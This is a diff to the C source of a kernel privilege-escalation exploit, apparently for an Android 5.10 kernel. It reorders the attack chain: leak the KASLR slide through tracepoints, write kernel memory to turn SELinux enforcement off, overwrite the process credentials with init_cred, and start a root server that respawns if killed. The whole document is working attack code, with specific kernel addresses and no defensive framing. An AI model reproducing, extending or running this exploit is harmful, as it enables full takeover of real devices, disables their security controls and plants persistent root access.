@@ -140,15 +140,50 @@ static void serve_root(void)
     }
 }
 
+static void apply_slide(const struct gl_offsets *off, uint64_t slide)
+{
+    g_kimage_slide = slide;
+    g_use_virtual = 1;
+    g_scratch_lo = gl_alias_of_image(off->sym_init_task);
+    g_init_area = g_scratch_lo;
+    g_fake_lock = gl_alias_of_image(off->sym_panic_buf) +
+                  gl_fake_lock_region_offset();
+    /* 209: use __log_buf 64K aligned address (byte2=0x9b odd keeps
+     * selinux_state initialized bit = 1) on the real image mapping */
+    g_selinux_value = gl_alias_of_image(0xffffffc00a9b0000ULL);
+}
+
+static int try_tp_slide(const struct gl_offsets *off, uint64_t *slide, const char *tag)
+{
+    struct gl_perf_ctx perf;
+    int rc;
+
+    printf("[*] %s: tracepoint perf open\n", tag);
+    errno = 0;
+    if (gl_perf_open(&perf, off, (pid_t)gl_get_tid()) != 0) {
+        printf("[-] %s: tracepoint perf open failed errno=%d (%s)\n",
+               tag, errno, strerror(errno));
+        return -1;
+    }
+    errno = 0;
+    rc = gl_leak_slide(&perf, slide);
+    if (rc != 0) {
+        printf("[-] %s: tracepoint slide leak failed errno=%d (%s)\n",
+               tag, errno, strerror(errno));
+    }
+    gl_perf_close(&perf);
+    return rc;
+}
+
 int main(void)
 {
     const struct gl_offsets *off = gl_profile();
-    struct gl_perf_ctx perf, brk;
+    struct gl_perf_ctx brk;
     uint64_t slide = 0;
     const struct gl_runtime_ids *ids;
     uint64_t init_cred;
     pid_t child;
-    int rc;
+    int rc, got = 0, attempt;
 
     log_open();
     setvbuf(stdout, NULL, _IONBF, 0);
@@ -170,10 +205,32 @@ int main(void)
     if (gl_trigger_run() != 0) { puts("[-] trigger failed"); return 2; }
     puts("[+] trigger ok"); dump_zp("after-trigger");
 
-    /* leak KASLR slide via hardware SAMPLE_IP before any kernel write */
-    {
-        uint64_t slide = 0;
-        int attempt, got = 0;
+    /* 1) non-destructive tracepoint slide leak while still enforcing */
+    puts("[*] step slide leak (tracepoint, pre-selinux)");
+    if (try_tp_slide(off, &slide, "pre-selinux") == 0) {
+        got = 1;
+        printf("[+] tracepoint slide=%#llx\n", (unsigned long long)slide);
+        apply_slide(off, slide);
+    }
+
+    /* 2) selinux write: virtual alias if slide known, else linear alias
+     *    (linear alias is the proven pearl 5.10.209 route, same kernel) */
+    printf("[*] step selinux write (%s)\n", got ? "virtual" : "linear");
+    if (gl_selinux_route(off) != 0) { puts("[-] selinux write failed"); return 3; }
+    puts("[+] selinux enforcing=0"); dump_zp("after-selinux");
+
+    /* 3) retry slide leak now that SELinux is permissive */
+    if (!got) {
+        puts("[*] step slide leak (tracepoint, post-selinux)");
+        if (try_tp_slide(off, &slide, "post-selinux") == 0) {
+            got = 1;
+            printf("[+] tracepoint slide=%#llx\n", (unsigned long long)slide);
+            apply_slide(off, slide);
+        }
+    }
+
+    /* 4) hardware SAMPLE_IP fallback */
+    if (!got) {
         printf("[*] step hw slide leak\n");
         for (attempt = 1; attempt <= 4; attempt++) {
             errno = 0;
@@ -182,30 +239,13 @@ int main(void)
             printf("[-] attempt %d failed errno=%d (%s)\n",
                    attempt, errno, strerror(errno));
         }
-        if (!got) {
-            puts("[-] hw slide leak failed after 4 attempts");
-            return 5;
+        if (got) {
+            printf("[+] slide=%#llx\n", (unsigned long long)slide);
+            apply_slide(off, slide);
         }
-        printf("[+] slide=%#llx\n", (unsigned long long)slide);
-
-        g_kimage_slide = slide;
-        g_use_virtual = 1;
-        g_scratch_lo = gl_alias_of_image(off->sym_init_task);
-        g_init_area = g_scratch_lo;
-        g_fake_lock = gl_alias_of_image(off->sym_panic_buf) +
-                      gl_fake_lock_region_offset();
-        /* 209: panic.buf block byte2=0x98 (even) would clear selinux_state
-         * initialized bit -> use __log_buf 0xffffffc00a9b0000 (byte2=0x9b) */
-        g_selinux_value = gl_alias_of_image(0xffffffc00a9b0000ULL);
-        printf("[*] virtual scratch=%#llx fake_lock=%#llx selinux_value=%#llx\n",
-               (unsigned long long)g_scratch_lo,
-               (unsigned long long)g_fake_lock,
-               (unsigned long long)g_selinux_value);
     }
 
-    printf("[*] step selinux write\n");
-    if (gl_selinux_route(off) != 0) { puts("[-] selinux write failed"); return 3; }
-    puts("[+] selinux enforcing=0"); dump_zp("after-selinux");
+    if (!got) { puts("[-] slide leak failed (tracepoint + hw both failed)"); return 5; }
 
     printf("[*] step task leak\n");
     if (gl_leak_task(&brk, g_kimage_slide) != 0) { puts("[-] task leak failed"); return 6; }
@@ -227,8 +267,6 @@ int main(void)
     if (rc != 0) { puts("[-] real_cred write failed"); return 9; }
     dump_zp("after-realcred");
 
-    /* with the fake lock in panic.buf, this repair does NOT dirty any
-     * user-visible page: it zeroes the stray 8 bytes at empty_zero_page+0 */
     printf("[*] step repair empty_zero_page[0]\n");
     rc = gl_write8(gl_alias_of_image(off->sym_zero_page), 0);
     printf("[*] repair rc=%d errno=%d\n", rc, errno);
@@ -255,8 +293,6 @@ int main(void)
         _exit(1);
     }
     printf("[+] server pid=%d (supervised)\n", child);
-    /* Parent stays alive (keeps the stale PI state referenced) and
-     * respawns the root daemon if it gets killed. */
     for (;;) {
         int st;
         pid_t r;
